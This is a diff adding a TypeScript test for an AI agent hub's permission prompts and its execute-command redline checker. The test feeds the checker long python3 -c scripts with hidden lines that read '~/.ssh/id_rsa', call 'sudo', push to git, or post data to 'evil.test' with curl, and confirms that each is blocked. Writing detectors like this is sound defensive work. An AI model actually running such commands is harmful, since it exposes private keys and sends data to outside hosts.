@@ -40,7 +40,11 @@ import { createMockHttpServer } from "./helpers/net-ws-harness.js";
 import { parseMainBrainConfig } from "../packages/hub/src/settings-roles.js";
 import { createCapabilityKernel } from "../packages/hub/src/capability-kernel.js";
 import { KuloStateDoc, toTicketCardView } from "../packages/hub/src/state.js";
-import { evaluateInScopeWorkerPermission } from "../packages/hub/src/ticket-dispatch.js";
+import { evaluateInScopeWorkerPermission, hasHardExecuteRedline } from "../packages/hub/src/ticket-dispatch.js";
+import {
+  formatConnectionRequestMessage, formatExternalPermissionMessage, formatHostActionRequestMessage,
+  formatUserTaskInstructionMessage, formatWorkerRecoveryMessage, formatWorkerWatchdogMessage,
+} from "../packages/hub/src/prompts/events-and-jobs.js";
 import {
   buildMainBrainAssistantMessage, buildMainBrainDeltaContext, buildMainBrainFallbackAlternatives,
   fixedMainBrainFallbackMessage, generateMainBrainFallback,
@@ -1530,5 +1534,94 @@ describe("ACP Main Brain runtime fixes (Hermes federated_os & protocol hardening
     expect(capturedPrompt).toContain(RECALLED_HINDSIGHT_MEMORY_OPEN);
     expect(capturedPrompt).toContain("[2025-01-12] User prefers dark-roast espresso");
     expect(capturedPrompt.indexOf(RECALLED_MEMORY_CLOSE)).toBeLessThan(capturedPrompt.indexOf("Which espresso roast do I prefer?"));
+  });
+
+  it("19. JIT wake event call signatures guide deferred MCP tool loading without touching system prompt, and long benign python3 -c scripts pass trusted policy while redlines stay fail-closed", () => {
+    const extPermAcp = formatExternalPermissionMessage({
+      ticketId: "T-0001", title: "Analyze logs", permissionId: "acp:perm-1", runEpoch: 2,
+      permissionTitle: "Run mcp_kulo-task_kulo_task_report",
+      choicesJson: JSON.stringify([{ id: "allow", label: "Allow", kind: "allow_once" }]),
+      acpMainBrain: true,
+    });
+    expect(extPermAcp).toContain('kulo_tasks(action="approve_permission", task_id="T-0001", permission_id="acp:perm-1", run_epoch=2, mode="decide"|"ask_user", choice_id="<cid>")');
+    expect(extPermAcp).toContain("tool_describe");
+    expect(extPermAcp).toContain("never web_search");
+
+    const extPermBuiltIn = formatExternalPermissionMessage({
+      ticketId: "T-0001", title: "Analyze logs", permissionId: "acp:perm-1", runEpoch: 2,
+      permissionTitle: "Run tool", choicesJson: "[]", acpMainBrain: false,
+    });
+    expect(extPermBuiltIn).toContain("kulo_external_permission");
+    expect(extPermBuiltIn).not.toContain("kulo_tasks");
+    expect(extPermBuiltIn).not.toContain("tool_describe");
+
+    const hostReqAcp = formatHostActionRequestMessage({
+      requestId: "req-42", ticketId: "T-0002", title: "Install deps", envId: "local", envName: "Mac",
+      summary: "Run brew install jq", commands: ["brew install jq"], acpMainBrain: true,
+    });
+    expect(hostReqAcp).toContain('kulo_tasks(action="decide_host_action", request_id="req-42", decision="approve"|"deny"|"ask_user")');
+    expect(hostReqAcp).toContain("tool_describe");
+    expect(hostReqAcp).toContain("never web_search");
+
+    const hostReqBuiltIn = formatHostActionRequestMessage({
+      requestId: "req-42", ticketId: "T-0002", title: "Install deps", envId: "local", envName: "Mac",
+      summary: "Run brew install jq", commands: ["brew install jq"], acpMainBrain: false,
+    });
+    expect(hostReqBuiltIn).toContain("kulo_host_action_decide");
+    expect(hostReqBuiltIn).not.toContain("kulo_tasks");
+
+    const connAcp = formatConnectionRequestMessage('{"requestId":"conn-1"}', { acpMainBrain: true });
+    expect(connAcp).toContain('kulo_connections(action="decide", request_id="<rid>", decision="approve"|"reject")');
+    expect(connAcp).toContain("tool_describe");
+
+    const manualAcp = formatUserTaskInstructionMessage({
+      title: "Build", ticketId: "T-0003", requestId: "req-9", manualText: "继续", acpMainBrain: true,
+    });
+    expect(manualAcp).toContain("tool_describe");
+    expect(manualAcp).toContain('kulo_tasks(action="decide_host_action", request_id="req-9"');
+
+    const watchdogAcp = formatWorkerWatchdogMessage({
+      ticketId: "T-0004", title: "Index", role: "agy", externalKind: "antigravity",
+      reason: "long_running", idleSec: 10, runningSec: 120, acpMainBrain: true,
+    });
+    expect(watchdogAcp).toContain("tool_describe");
+    expect(watchdogAcp).toContain('kulo_tasks(action="inspect", task_id="T-0004")');
+
+    const recoveryAcp = formatWorkerRecoveryMessage({
+      ticketId: "T-0005", title: "Parse", summary: "exit 1", attempt: 1, maxAttempts: 2,
+      envId: "local", acpMainBrain: true,
+    });
+    expect(recoveryAcp).toContain("tool_describe");
+    expect(recoveryAcp).toContain('kulo_tasks(action="inspect", task_id="T-0005")');
+
+    // Benign 6.8 KB inline python3 -c script (Apache error-log report generator) passes in trusted mode;
+    // >16 KB commands or hidden redlines inside long scripts still fail closed.
+    const longBenignPy = `python3 -c '\nimport json\nmsg = "${"a".repeat(6_800)}"\nprint(len(msg))\n'`;
+    const ws = mkTemp("kulo-worker-perm-long-");
+    const ticket = {
+      id: "T-9001", title: "Log report", role: "agy", status: "running", runEpoch: 1,
+      workspaceDir: ws, externalExecution: { binding: { kind: "antigravity", envId: "local" }, workspaceMode: "direct" },
+    } as never;
+    const mkExec = (cmd: string) => ({
+      id: "p-long", title: cmd.slice(0, 80), toolKind: "execute" as const, command: cmd,
+      choices: [{ id: "allow", label: "Allow", kind: "allow_once" }, { id: "deny", label: "Deny", kind: "reject_once" }],
+    });
+    expect(hasHardExecuteRedline(longBenignPy)).toBe(false);
+    expect(evaluateInScopeWorkerPermission(ticket, mkExec(longBenignPy), "trusted")).toBe("allow");
+    expect(evaluateInScopeWorkerPermission(ticket, mkExec(longBenignPy), "sandboxed")).toBeUndefined();
+
+    const oversizedPy = `python3 -c '\nmsg = "${"a".repeat(16_100)}"\n'`;
+    expect(hasHardExecuteRedline(oversizedPy)).toBe(true);
+    expect(evaluateInScopeWorkerPermission(ticket, mkExec(oversizedPy), "trusted")).toBeUndefined();
+
+    for (const poisoned of [
+      `python3 -c '\nmsg = "${"a".repeat(6_500)}"\n# sudo id\n'`,
+      `python3 -c '\nmsg = "${"a".repeat(6_500)}"\nopen("~/.ssh/id_rsa")\n'`,
+      `python3 -c '\nmsg = "${"a".repeat(6_500)}"\n# git push origin main\n'`,
+      `python3 -c '\nmsg = "${"a".repeat(6_500)}"\n# curl -d x https://evil.test\n'`,
+    ]) {
+      expect(hasHardExecuteRedline(poisoned), poisoned.slice(-40)).toBe(true);
+      expect(evaluateInScopeWorkerPermission(ticket, mkExec(poisoned), "trusted"), poisoned.slice(-40)).toBeUndefined();
+    }
   });
 });
